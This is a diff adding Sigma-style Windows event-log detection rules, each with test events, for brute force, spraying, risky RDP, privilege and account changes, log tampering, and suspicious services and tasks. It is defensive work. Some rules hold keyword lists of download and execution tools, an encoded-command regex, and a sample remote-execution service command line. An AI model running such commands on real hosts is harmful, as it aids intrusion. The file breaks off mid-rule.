@@ -1,0 +1,1674 @@
+# Windows: what its event logs tell. What no log has unless it is turned on
+# (which programs are started, and with what) comes from Sysmon, or from
+# "Audit Process Creation" with command lines.
+title: Sign-in to Windows failed
+id: fe569649-a829-4381-8731-1a3ae64ac6b5
+name: windows_login_failed
+status: stable
+level: low
+description: >-
+  Someone gave a wrong name or password to Windows, at Remote Desktop, a
+  share or another service. One is a typing mistake; the rules that follow
+  this one count them.
+tags: [attack.credential-access, attack.t1110]
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4625
+  kerberos:
+    EventID: 4771
+    Status: '0x18'
+  computer:
+    TargetUserName|endswith: $
+  condition: (selection or kerberos) and not computer
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4625, TargetUserName: Administrator, LogonType: 3, SubStatus: '0xc000006a', IpAddress: '::ffff:203.0.113.7'}
+      - windows: {Channel: Security, EventID: 4771, TargetUserName: bob, Status: '0x18', IpAddress: '::ffff:10.0.0.9'}
+    benign:
+      - windows: {Channel: Security, EventID: 4771, TargetUserName: bob, Status: '0x17', IpAddress: '::ffff:10.0.0.9'}
+      - windows: {Channel: Security, EventID: 4625, TargetUserName: WEB01$, LogonType: 3, IpAddress: 10.0.0.9}
+      - windows: {Channel: Security, EventID: 4624, TargetUserName: bob, LogonType: 3, IpAddress: 10.0.0.9}
+---
+title: Sign-in to Windows
+id: 495941fa-42ff-42ca-a9ca-172294c7256a
+name: windows_login
+status: stable
+level: informational
+description: >-
+  Someone signed in to Windows from another machine. Not an alert by itself;
+  other rules follow it.
+tags: [attack.initial-access, attack.t1078]
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4624
+    LogonType: [3, 7, 8, 10]
+    IpAddress|exists: true
+  nobody:
+    TargetUserName: ANONYMOUS LOGON
+  computer:
+    TargetUserName|endswith: $
+  condition: selection and not (nobody or computer)
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4624, TargetUserName: bob, LogonType: 10, IpAddress: 203.0.113.7}
+    benign:
+      - windows: {Channel: Security, EventID: 4624, TargetUserName: bob, LogonType: 2, IpAddress: 127.0.0.1}
+      - windows: {Channel: Security, EventID: 4624, TargetUserName: SYSTEM, LogonType: 5, IpAddress: '-'}
+      - windows: {Channel: Security, EventID: 4624, TargetUserName: ANONYMOUS LOGON, LogonType: 3, IpAddress: 10.0.0.9}
+      - windows: {Channel: Security, EventID: 4624, TargetUserName: WEB01$, LogonType: 3, IpAddress: 10.0.0.9}
+---
+title: Windows passwords being guessed
+id: 2bb705bd-a3f9-48dc-b146-79ab6e5eb06f
+name: windows_brute_force
+status: stable
+level: medium
+description: >-
+  One address failed to sign in to Windows 10 times within 2 minutes. That
+  is a program trying passwords. If it goes on, block the address, and let
+  Remote Desktop be reached through a VPN only.
+tags: [attack.credential-access, attack.t1110.001]
+falsepositives:
+  - A service, a mapped drive or a phone with an old password
+correlation:
+  type: event_count
+  rules: [windows_login_failed]
+  group-by: [source.ip]
+  timespan: 2m
+  condition:
+    gte: 10
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4625, TargetUserName: Administrator, LogonType: 3, IpAddress: 203.0.113.7, IpPort: '5{n}'}
+        repeat: 10
+        every: 3s
+    benign:
+      - windows: {Channel: Security, EventID: 4625, TargetUserName: bob, LogonType: 10, IpAddress: 198.51.100.4}
+        repeat: 4
+        every: 5s
+      - windows: {Channel: Security, EventID: 4625, TargetUserName: bob, LogonType: 10, IpAddress: 198.51.100.4}
+        repeat: 40
+        every: 1m
+---
+title: One address trying many Windows accounts
+id: 9cb2decc-0a8a-47e8-ba78-ea1a670296cf
+name: windows_spray
+status: stable
+level: high
+description: >-
+  One address tried 8 different accounts of Windows within 10 minutes: one
+  password for everybody, which locks nobody out, or a search for accounts
+  that exist.
+tags: [attack.credential-access, attack.t1110.003]
+falsepositives:
+  - A terminal server or a gateway that many people sign in through
+correlation:
+  type: value_count
+  rules: [windows_login_failed]
+  group-by: [source.ip]
+  timespan: 10m
+  condition:
+    field: user.name
+    gte: 8
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4625, TargetUserName: 'user{n}', LogonType: 3, IpAddress: 10.0.0.66}
+        repeat: 8
+        every: 30s
+    benign:
+      - windows: {Channel: Security, EventID: 4625, TargetUserName: bob, LogonType: 3, IpAddress: 10.0.0.66}
+        repeat: 9
+        every: 30s
+---
+title: Sign-in to Windows after guessing passwords
+id: b23c5423-f75f-4e6c-9916-777a9081d8ee
+name: windows_break_in
+status: stable
+level: critical
+description: >-
+  An address that was guessing passwords of Windows then signed in. Treat
+  the account and the host as taken: cut the host off, change the password,
+  and look at what was started.
+tags: [attack.initial-access, attack.credential-access, attack.t1110.001, attack.t1078]
+falsepositives:
+  - Someone who forgot a password and remembered it after 10 tries
+correlation:
+  type: temporal_ordered
+  rules: [windows_brute_force, windows_login]
+  group-by: [source.ip]
+  timespan: 1h
+  generate: true
+wardeon:
+  tests:
+    attack:
+      - events:
+          - windows: {Channel: Security, EventID: 4625, TargetUserName: Administrator, LogonType: 3, IpAddress: 203.0.113.7}
+            repeat: 12
+          - windows: {Channel: Security, EventID: 4624, TargetUserName: Administrator, LogonType: 3, IpAddress: 203.0.113.7}
+    benign:
+      - events:
+          - windows: {Channel: Security, EventID: 4625, TargetUserName: Administrator, LogonType: 3, IpAddress: 203.0.113.7}
+            repeat: 12
+          - windows: {Channel: Security, EventID: 4624, TargetUserName: Administrator, LogonType: 3, IpAddress: 198.51.100.4}
+      - events:
+          - windows: {Channel: Security, EventID: 4625, TargetUserName: bob, LogonType: 10, IpAddress: 198.51.100.4}
+            repeat: 2
+          - windows: {Channel: Security, EventID: 4624, TargetUserName: bob, LogonType: 10, IpAddress: 198.51.100.4}
+---
+title: Windows account locked
+id: 7df586b2-a9fc-467c-adb3-27be66ffc388
+name: windows_account_locked
+status: stable
+level: low
+description: >-
+  Too many wrong passwords were given for an account, so Windows lets nobody
+  use it for a while. The alert has the machine they came from.
+tags: [attack.credential-access, attack.t1110]
+falsepositives:
+  - Someone who forgot a password, or a service with an old one
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4740
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4740, TargetUserName: bob, TargetDomainName: PC7, TargetSid: S-1-5-21-1-2-3-1104, SubjectUserName: DC01$}
+    benign:
+      - windows: {Channel: Security, EventID: 4767, TargetUserName: bob, TargetDomainName: CORP, SubjectUserName: alice}
+---
+title: Many Windows accounts locked
+id: ea7173e4-1b27-48f2-ba8d-a48c6f8c9b77
+status: stable
+level: high
+description: >-
+  Five accounts were locked within 10 minutes. Somebody is trying passwords
+  for all of them, and keeps people from their work with it.
+tags: [attack.credential-access, attack.impact, attack.t1110.003, attack.t1531]
+correlation:
+  type: value_count
+  rules: [windows_account_locked]
+  group-by: [host.name]
+  timespan: 10m
+  generate: true
+  condition:
+    field: user.name
+    gte: 5
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4740, TargetUserName: 'user{n}', TargetDomainName: KALI}
+        repeat: 5
+        every: 20s
+    benign:
+      - windows: {Channel: Security, EventID: 4740, TargetUserName: bob, TargetDomainName: PC7}
+        repeat: 6
+        every: 20s
+---
+title: Remote Desktop used from the internet
+id: feb771f6-e84d-4925-8d72-ccd1bf84e5af
+status: stable
+level: medium
+description: >-
+  Someone signed in by Remote Desktop from a public address. It is the door
+  most ransomware comes in by: let it be reached through a VPN or a gateway
+  only.
+tags: [attack.initial-access, attack.lateral-movement, attack.t1133, attack.t1021.001]
+falsepositives:
+  - A server that is meant to be managed this way
+logsource:
+  product: windows
+detection:
+  security:
+    Channel: Security
+    EventID: 4624
+    LogonType: 10
+    IpAddress|exists: true
+  sessions:
+    Channel: Microsoft-Windows-TerminalServices-LocalSessionManager/Operational
+    EventID: [21, 25]
+    IpAddress|exists: true
+  near:
+    IpAddress|cidr:
+      - 10.0.0.0/8
+      - 172.16.0.0/12
+      - 192.168.0.0/16
+      - 100.64.0.0/10
+      - 169.254.0.0/16
+      - 127.0.0.0/8
+      - ::1/128
+      - fc00::/7
+      - fe80::/10
+  condition: (security or sessions) and not near
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4624, TargetUserName: bob, LogonType: 10, IpAddress: 203.0.113.7}
+      - windows: {Channel: Microsoft-Windows-TerminalServices-LocalSessionManager/Operational, EventID: 21, User: 'CORP\bob', SessionID: 2, Address: 203.0.113.7}
+    benign:
+      - windows: {Channel: Security, EventID: 4624, TargetUserName: bob, LogonType: 10, IpAddress: 192.168.1.20}
+      - windows: {Channel: Security, EventID: 4624, TargetUserName: bob, LogonType: 3, IpAddress: 203.0.113.7}
+      - windows: {Channel: Microsoft-Windows-TerminalServices-LocalSessionManager/Operational, EventID: 21, User: 'CORP\bob', SessionID: 1, Address: LOCAL}
+---
+title: Password of someone else used without signing in
+id: 8707e3de-a666-4734-b884-c8cee6bd3dc3
+status: stable
+level: medium
+description: >-
+  A program was started that is another account on the network and this one on
+  the host. That is what "runas /netonly" does, and what Mimikatz does to use
+  a stolen hash in place of a password.
+tags: [attack.lateral-movement, attack.t1550.002]
+falsepositives:
+  - An administrator who uses runas /netonly
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4624
+    LogonType: 9
+    LogonProcessName: seclogo
+    AuthenticationPackageName: Negotiate
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4624, TargetUserName: eve, LogonType: 9, LogonProcessName: 'seclogo', AuthenticationPackageName: Negotiate}
+    benign:
+      - windows: {Channel: Security, EventID: 4624, TargetUserName: eve, LogonType: 2, LogonProcessName: 'User32', AuthenticationPackageName: Negotiate}
+---
+title: Password of SQL Server wrong
+id: e74c6c43-3eaa-4897-9e41-9c3167f0b2e7
+name: mssql_login_failed
+status: stable
+level: low
+description: >-
+  Someone gave a wrong name or password to SQL Server. The rule that follows
+  this one counts them.
+tags: [attack.credential-access, attack.t1110]
+logsource:
+  product: windows
+  service: application
+detection:
+  selection:
+    Provider_Name|startswith: MSSQL
+    EventID: 18456
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Application, Provider_Name: MSSQLSERVER, EventID: 18456, Data: [sa, 'Reason: Password did not match that for the login provided.', '[CLIENT: 203.0.113.7]']}
+    benign:
+      - windows: {Channel: Application, Provider_Name: MSSQLSERVER, EventID: 18454, Data: [sa, '[CLIENT: 203.0.113.7]']}
+---
+title: Passwords of SQL Server being guessed
+id: 31e02a7c-3a09-44ab-9ec9-5b4457f90e84
+status: stable
+level: medium
+description: >-
+  One address failed to sign in to SQL Server 10 times within 2 minutes. Once
+  in as "sa", it can run commands on the host. Let only the servers that need
+  the database reach it.
+tags: [attack.credential-access, attack.t1110.001]
+falsepositives:
+  - An app with an old password
+correlation:
+  type: event_count
+  rules: [mssql_login_failed]
+  group-by: [source.ip]
+  timespan: 2m
+  condition:
+    gte: 10
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Application, Provider_Name: MSSQL$WEB, EventID: 18456, Data: [sa, 'Reason: x.', '[CLIENT: 203.0.113.7]']}
+        repeat: 10
+        every: 2s
+    benign:
+      - windows: {Channel: Application, Provider_Name: MSSQL$WEB, EventID: 18456, Data: [app, 'Reason: x.', '[CLIENT: 10.0.0.5]']}
+        repeat: 5
+        every: 2s
+---
+title: SQL Server may run commands on the host
+id: b4ffc1d2-cf58-4469-be1d-6ca08d710469
+status: stable
+level: high
+description: >-
+  xp_cmdshell was turned on. Whoever can query the database as its
+  administrator can now run any command on this host, which is why somebody
+  who broke in to it turns it on.
+tags: [attack.execution, attack.persistence, attack.t1505.001, attack.t1059.003]
+falsepositives:
+  - A tool that turns it on for a moment during its setup
+logsource:
+  product: windows
+  service: application
+detection:
+  selection:
+    Provider_Name|startswith: MSSQL
+    EventID: 15457
+    Data|contains: xp_cmdshell 0 1
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Application, Provider_Name: MSSQLSERVER, EventID: 15457, Data: [xp_cmdshell, '0', '1']}
+    benign:
+      - windows: {Channel: Application, Provider_Name: MSSQLSERVER, EventID: 15457, Data: [xp_cmdshell, '1', '0']}
+      - windows: {Channel: Application, Provider_Name: MSSQLSERVER, EventID: 15457, Data: [show advanced options, '0', '1']}
+---
+title: Account created on Windows
+id: e166239a-de74-47d9-9cb4-1b5625fdc2f3
+status: stable
+level: low
+description: A new account was created. Check that someone meant to.
+tags: [attack.persistence, attack.t1136.001, attack.t1136.002]
+falsepositives:
+  - A new colleague, or a program that brings its own account
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4720
+  hidden:
+    TargetUserName|endswith: $
+  condition: selection and not hidden
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4720, TargetUserName: svc_backup, TargetDomainName: WEB01, TargetSid: S-1-5-21-1-2-3-1005, SubjectUserName: Administrator}
+    benign:
+      - windows: {Channel: Security, EventID: 4722, TargetUserName: bob, TargetDomainName: WEB01, TargetSid: S-1-5-21-1-2-3-1001, SubjectUserName: Administrator}
+      - windows: {Channel: Security, EventID: 4741, TargetUserName: PC8$, TargetDomainName: CORP, SubjectUserName: alice}
+---
+title: Account made to look like a computer
+id: 762061f5-a62d-4793-bfe6-703f33da3de7
+status: stable
+level: high
+description: >-
+  The name of a new account for a person ends with a $, as those of computers
+  do. "net user" does not list such an account, so nobody notices it.
+tags: [attack.persistence, attack.defense-evasion, attack.t1136.001, attack.t1564.002]
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: [4720, 4781]
+  name:
+    TargetUserName|endswith: $
+  renamed:
+    NewTargetUserName|endswith: $
+  computer:
+    OldTargetUserName|endswith: $
+  condition: selection and (name or renamed) and not computer
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4720, TargetUserName: support$, TargetDomainName: WEB01, SubjectUserName: Administrator}
+      - windows: {Channel: Security, EventID: 4781, OldTargetUserName: support, NewTargetUserName: support$, SubjectUserName: Administrator}
+    benign:
+      - windows: {Channel: Security, EventID: 4720, TargetUserName: support, TargetDomainName: WEB01, SubjectUserName: Administrator}
+      - windows: {Channel: Security, EventID: 4741, TargetUserName: PC8$, TargetDomainName: CORP, SubjectUserName: alice}
+      - windows: {Channel: Security, EventID: 4781, OldTargetUserName: PC8$, NewTargetUserName: PC9$, SubjectUserName: alice}
+---
+title: Windows account given administrator rights
+id: d92b6b83-0314-4e38-9bf0-8b59c21a82dd
+status: stable
+level: high
+description: >-
+  An account was added to a group whose members are administrators of this
+  host or of the domain, or can become one.
+tags: [attack.persistence, attack.privilege-escalation, attack.t1098.007]
+falsepositives:
+  - Setting up a new administrator
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: [4728, 4732, 4756]
+  # By number, for the names are in the language of the host: Administrators,
+  # the operators of accounts, servers, printers and backups, Hyper-V's.
+  host:
+    TargetSid: [S-1-5-32-544, S-1-5-32-548, S-1-5-32-549, S-1-5-32-550, S-1-5-32-551, S-1-5-32-578]
+  # The administrators of the domain, its schema and the enterprise, and who
+  # may make group policies or keys that stand for others.
+  domain:
+    TargetSid|re: '^S-1-5-21-.*-(512|518|519|520|526|527)$'
+  dns:
+    TargetUserName: DnsAdmins
+  condition: selection and (host or domain or dns)
+wardeon:
+  group-by: [host.name, group.name]
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4732, MemberName: '-', MemberSid: S-1-5-21-1-2-3-1005, TargetUserName: Administratoren, TargetDomainName: Builtin, TargetSid: S-1-5-32-544, SubjectUserName: eve}
+      - windows: {Channel: Security, EventID: 4728, MemberName: 'CN=eve,CN=Users,DC=corp', TargetUserName: Domain Admins, TargetDomainName: CORP, TargetSid: S-1-5-21-1-2-3-512, SubjectUserName: alice}
+      - windows: {Channel: Security, EventID: 4732, MemberSid: S-1-5-21-1-2-3-1005, TargetUserName: DnsAdmins, TargetDomainName: CORP, TargetSid: S-1-5-21-1-2-3-1101, SubjectUserName: alice}
+    benign:
+      - windows: {Channel: Security, EventID: 4732, MemberSid: S-1-5-21-1-2-3-1005, TargetUserName: Users, TargetDomainName: Builtin, TargetSid: S-1-5-32-545, SubjectUserName: alice}
+      - windows: {Channel: Security, EventID: 4728, MemberSid: S-1-5-21-1-2-3-1005, TargetUserName: Domain Users, TargetDomainName: CORP, TargetSid: S-1-5-21-1-2-3-513, SubjectUserName: alice}
+      - windows: {Channel: Security, EventID: 4733, MemberSid: S-1-5-21-1-2-3-1005, TargetUserName: Administrators, TargetDomainName: Builtin, TargetSid: S-1-5-32-544, SubjectUserName: alice}
+---
+title: Windows account may now sign in from elsewhere
+id: df709478-651b-471e-a727-1eafa8af521c
+status: stable
+level: medium
+description: >-
+  An account was added to the group that may use Remote Desktop, or the one
+  that may manage this host over the network.
+tags: [attack.persistence, attack.t1098.007, attack.t1021.001, attack.t1021.006]
+falsepositives:
+  - Somebody who needs it for work
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: [4728, 4732, 4756]
+    TargetSid: [S-1-5-32-555, S-1-5-32-580]
+  condition: selection
+wardeon:
+  group-by: [host.name, group.name]
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4732, MemberSid: S-1-5-21-1-2-3-1005, TargetUserName: Remote Desktop Users, TargetDomainName: Builtin, TargetSid: S-1-5-32-555, SubjectUserName: eve}
+    benign:
+      - windows: {Channel: Security, EventID: 4732, MemberSid: S-1-5-21-1-2-3-1005, TargetUserName: Performance Log Users, TargetDomainName: Builtin, TargetSid: S-1-5-32-559, SubjectUserName: alice}
+---
+title: Password of the built-in administrator changed
+id: 79024858-a88e-4b0f-907a-0bc5af8f20a7
+status: stable
+level: medium
+description: >-
+  The password of the account that Windows itself has for administrators was
+  changed. It cannot be locked out, whatever it is called.
+tags: [attack.persistence, attack.t1098]
+falsepositives:
+  - Planned rotation, or Windows LAPS, which does it every month
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: [4723, 4724]
+    TargetSid|startswith: S-1-5-21-
+    TargetSid|endswith: '-500'
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4724, TargetUserName: Administrator, TargetDomainName: WEB01, TargetSid: S-1-5-21-1-2-3-500, SubjectUserName: eve}
+    benign:
+      - windows: {Channel: Security, EventID: 4724, TargetUserName: bob, TargetDomainName: WEB01, TargetSid: S-1-5-21-1-2-3-1500, SubjectUserName: alice}
+---
+title: Guest account turned on
+id: 5f99000e-40d3-477e-8ba0-969c4049f9bc
+status: stable
+level: high
+description: >-
+  The guest account of Windows was turned on, with which anybody can sign in
+  without a password. Nothing today needs it.
+tags: [attack.persistence, attack.initial-access, attack.t1078.001]
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4722
+    TargetSid|endswith: '-501'
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4722, TargetUserName: Gast, TargetDomainName: WEB01, TargetSid: S-1-5-21-1-2-3-501, SubjectUserName: eve}
+    benign:
+      - windows: {Channel: Security, EventID: 4722, TargetUserName: bob, TargetDomainName: WEB01, TargetSid: S-1-5-21-1-2-3-1001, SubjectUserName: alice}
+      - windows: {Channel: Security, EventID: 4725, TargetUserName: Gast, TargetDomainName: WEB01, TargetSid: S-1-5-21-1-2-3-501, SubjectUserName: alice}
+---
+title: Rights of another account given to this one
+id: f13987b7-68a8-4be7-9124-4aedca3da52e
+status: stable
+level: high
+description: >-
+  The identity of another account was added to the history of this one, so it
+  may do all that the other may, and no list of a group shows it. It is meant
+  for moving accounts between domains.
+tags: [attack.privilege-escalation, attack.persistence, attack.t1134.005]
+falsepositives:
+  - Accounts being moved from another domain
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: [4765, 4766]
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4765, SourceUserName: 'CORP\Administrator', SourceSid: S-1-5-21-1-2-3-500, TargetUserName: eve, TargetDomainName: CORP, TargetSid: S-1-5-21-1-2-3-1105, SubjectUserName: alice}
+    benign:
+      - windows: {Channel: Security, EventID: 4738, TargetUserName: eve, TargetDomainName: CORP, SidHistory: '-', SubjectUserName: alice}
+---
+title: Rules for passwords and lockout changed
+id: bb20ea61-58bc-4f31-a6b2-6ee0d41b8be3
+status: stable
+level: medium
+description: >-
+  How long a password has to be, or after how many wrong ones an account is
+  locked, is not what it was.
+tags: [attack.defense-evasion, attack.t1484.001]
+falsepositives:
+  - An administrator who changed the policy
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4739
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4739, DomainPolicyChanged: Lockout Policy, DomainName: WEB01, LockoutThreshold: '0', SubjectUserName: eve}
+    benign:
+      - windows: {Channel: Security, EventID: 4738, TargetUserName: bob, TargetDomainName: WEB01, SubjectUserName: alice}
+---
+title: Windows event log cleared
+id: 65d26f60-2438-481e-ac0e-fb5c14cfb527
+status: stable
+level: high
+description: >-
+  Somebody emptied a log of Windows. What was in it until then is here, as
+  the agent sent it: look at what happened just before.
+tags: [attack.defense-evasion, attack.t1070.001]
+falsepositives:
+  - Setting up a host from an image
+logsource:
+  product: windows
+detection:
+  security:
+    Channel: Security
+    EventID: 1102
+  others:
+    Channel: System
+    EventID: 104
+  condition: security or others
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, Provider_Name: Microsoft-Windows-Eventlog, EventID: 1102, SubjectUserName: eve, SubjectDomainName: CORP}
+      - windows: {Channel: System, Provider_Name: Microsoft-Windows-Eventlog, EventID: 104, SubjectUserName: eve, UserData: {Channel: Microsoft-Windows-PowerShell/Operational}}
+    benign:
+      - windows: {Channel: Security, Provider_Name: Microsoft-Windows-Eventlog, EventID: 1100}
+      - windows: {Channel: Application, Provider_Name: Contoso, EventID: 104, Data: Started}
+---
+title: Security log of Windows is full
+id: fe04a283-6527-4158-8ffb-492d478b6370
+status: stable
+level: medium
+description: >-
+  Windows is set to keep old events rather than write new ones, and its
+  Security log is full. Nothing more is written to it, and so nothing more is
+  seen, until somebody empties it or lets it replace old events.
+tags: [attack.defense-evasion, attack.t1562.002]
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 1104
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, Provider_Name: Microsoft-Windows-Eventlog, EventID: 1104}
+    benign:
+      - windows: {Channel: Security, Provider_Name: Microsoft-Windows-Eventlog, EventID: 1105}
+---
+title: Windows writes less down than it did
+id: 52d9a31e-7749-4a28-86dc-3fa290c35a2d
+status: stable
+level: high
+description: >-
+  The audit policy was changed so that something is no longer written to the
+  Security log. Attackers do this so that what follows is not seen.
+tags: [attack.defense-evasion, attack.t1562.002]
+falsepositives:
+  - An administrator, or a group policy, that changed what is audited
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4719
+    # Success removed, and failure removed.
+    AuditPolicyChanges|contains: ['%%8448', '%%8450']
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4719, SubjectUserName: eve, CategoryId: '%%8274', SubcategoryGuid: '{0CCE9215-69AE-11D9-BED3-505054503030}', AuditPolicyChanges: '%%8448, %%8450'}
+    benign:
+      - windows: {Channel: Security, EventID: 4719, SubjectUserName: alice, CategoryId: '%%8274', AuditPolicyChanges: '%%8449, %%8451'}
+---
+title: Service installed on Windows
+id: 0a1721ca-f453-46ce-a8a6-afabfbcc11ff
+status: stable
+level: low
+description: >-
+  A program was set up to run as a service, which starts with the host and
+  mostly has all rights. Check that it belongs to something you installed.
+tags: [attack.persistence, attack.privilege-escalation, attack.t1543.003]
+falsepositives:
+  - A program being installed or updated
+logsource:
+  product: windows
+detection:
+  selection:
+    Channel: System
+    Provider_Name: Service Control Manager
+    EventID: 7045
+  # Comes with each update of its signatures.
+  defender:
+    ImagePath|contains: '\Microsoft\Windows Defender\'
+  condition: selection and not defender
+wardeon:
+  group-by: [host.name]
+  tests:
+    attack:
+      - windows: {Channel: System, Provider_Name: Service Control Manager, EventID: 7045, ServiceName: Updater, ImagePath: 'C:\Program Files\Updater\updater.exe', ServiceType: user mode service, AccountName: LocalSystem}
+    benign:
+      - windows: {Channel: System, Provider_Name: Service Control Manager, EventID: 7045, ServiceName: MpKslDrv, ImagePath: 'C:\ProgramData\Microsoft\Windows Defender\Definition Updates\{1}\MpKslDrv.sys', ServiceType: kernel mode driver}
+      - windows: {Channel: System, Provider_Name: Service Control Manager, EventID: 7040, param1: Updater, param2: demand start, param3: auto start}
+---
+title: Service that runs a command
+id: 4a08af1b-1c5b-405e-a6d9-4a7c9fd937bb
+status: stable
+level: critical
+description: >-
+  A service was installed that is a shell with a command, or a program from
+  a folder for passing files. That is how tools such as Cobalt Strike,
+  Metasploit and Impacket run a command on another host as the system itself.
+  Cut the host off and look at where the sign-in before it came from.
+tags: [attack.execution, attack.lateral-movement, attack.t1569.002, attack.t1543.003, attack.t1021.002]
+falsepositives:
+  - A tool that unpacks its driver to a temporary folder
+logsource:
+  product: windows
+detection:
+  installed:
+    - Channel: System
+      EventID: 7045
+    - Channel: Security
+      EventID: 4697
+  system:
+    ImagePath|contains:
+      - '%COMSPEC%'
+      - 'cmd /'
+      - 'cmd.exe /'
+      - 'cmd.exe" /'
+      - powershell
+      - pwsh
+      - mshta
+      - regsvr32
+      - certutil
+      - bitsadmin
+      - '\127.0.0.1\'
+      - '\localhost\'
+      - 'ADMIN$'
+      - '\Temp\'
+      - '\AppData\'
+      - '\Users\Public\'
+      - '\PerfLogs\'
+      - '$Recycle.Bin'
+      - 'rundll32'
+  security:
+    ServiceFileName|contains:
+      - '%COMSPEC%'
+      - 'cmd /'
+      - 'cmd.exe /'
+      - 'cmd.exe" /'
+      - powershell
+      - pwsh
+      - mshta
+      - regsvr32
+      - certutil
+      - bitsadmin
+      - '\127.0.0.1\'
+      - '\localhost\'
+      - 'ADMIN$'
+      - '\Temp\'
+      - '\AppData\'
+      - '\Users\Public\'
+      - '\PerfLogs\'
+      - '$Recycle.Bin'
+      - 'rundll32'
+  # Eight letters by chance, as Metasploit has it.
+  by_chance:
+    ImagePath|re|i: '^(%systemroot%|c:\\windows)\\[a-z]{8}\.exe$'
+  condition: installed and (system or security or by_chance)
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: System, Provider_Name: Service Control Manager, EventID: 7045, ServiceName: BTOBTO, ImagePath: '%COMSPEC% /Q /c echo cd ^> \\127.0.0.1\C$\__output 2^>^&1 > %TEMP%\execute.bat', AccountName: LocalSystem}
+      - windows: {Channel: System, Provider_Name: Service Control Manager, EventID: 7045, ServiceName: xKqP, ImagePath: '%SystemRoot%\vGhTrWqa.exe', AccountName: LocalSystem}
+      - windows: {Channel: Security, EventID: 4697, ServiceName: a1b2c3d, ServiceFileName: '\\WEB01\ADMIN$\a1b2c3d.exe', ServiceType: '0x10', SubjectUserName: eve}
+    benign:
+      - windows: {Channel: System, Provider_Name: Service Control Manager, EventID: 7045, ServiceName: edgeupdate, ImagePath: '"C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe" /svc', AccountName: LocalSystem}
+      - windows: {Channel: System, Provider_Name: Service Control Manager, EventID: 7045, ServiceName: Sysmon64, ImagePath: 'C:\Windows\Sysmon64.exe', AccountName: LocalSystem}
+---
+title: PsExec ran something on this host
+id: b4701489-0269-4012-b297-18fa560754fa
+status: stable
+level: medium
+description: >-
+  PsExec lets an administrator, or whoever has the password of one, run a
+  program on another host. Ransomware is most often spread with it.
+tags: [attack.execution, attack.lateral-movement, attack.t1569.002, attack.t1021.002, attack.s0029]
+falsepositives:
+  - An administrator who works with it
+logsource:
+  product: windows
+  service: system
+detection:
+  event:
+    EventID: 7045
+  name:
+    ServiceName|contains: PSEXESVC
+  program:
+    ImagePath|contains: [PSEXESVC, paexec, remcom, csexec]
+  condition: event and (name or program)
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: System, Provider_Name: Service Control Manager, EventID: 7045, ServiceName: PSEXESVC, ImagePath: '%SystemRoot%\PSEXESVC.exe', AccountName: LocalSystem}
+      - windows: {Channel: System, Provider_Name: Service Control Manager, EventID: 7045, ServiceName: help, ImagePath: 'C:\Windows\PAExec-612-KALI.exe', AccountName: LocalSystem}
+    benign:
+      - windows: {Channel: System, Provider_Name: Service Control Manager, EventID: 7045, ServiceName: Spooler2, ImagePath: '%SystemRoot%\System32\spool.exe', AccountName: LocalSystem}
+---
+title: Scheduled task that runs a command
+id: 1caca071-fdb2-40f4-b651-7ad55ed36c88
+status: stable
+level: high
+description: >-
+  A task was created or changed that runs a shell with something to hide, or
+  a program from a folder anybody can write to.
+tags: [attack.persistence, attack.execution, attack.t1053.005]
+falsepositives:
+  - A script of an administrator that a task runs with -EncodedCommand
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: [4698, 4702]
+  hidden:
+    TaskContent|re|i: '-e(c|n|nc|nco[a-z]*)?\s+["'']?[a-z0-9+/=]{24,}'
+  command:
+    TaskContent|contains:
+      - mshta
+      - 'javascript:'
+      - certutil
+      - bitsadmin
+      - DownloadString
+      - DownloadFile
+      - Invoke-WebRequest
+      - FromBase64String
+      - '\Temp\'
+      - '\Users\Public\'
+      - '\PerfLogs\'
+      - '\AppData\Roaming\'
+      - '\127.0.0.1\'
+  condition: selection and (hidden or command)
+wardeon:
+  tests:
+    attack:
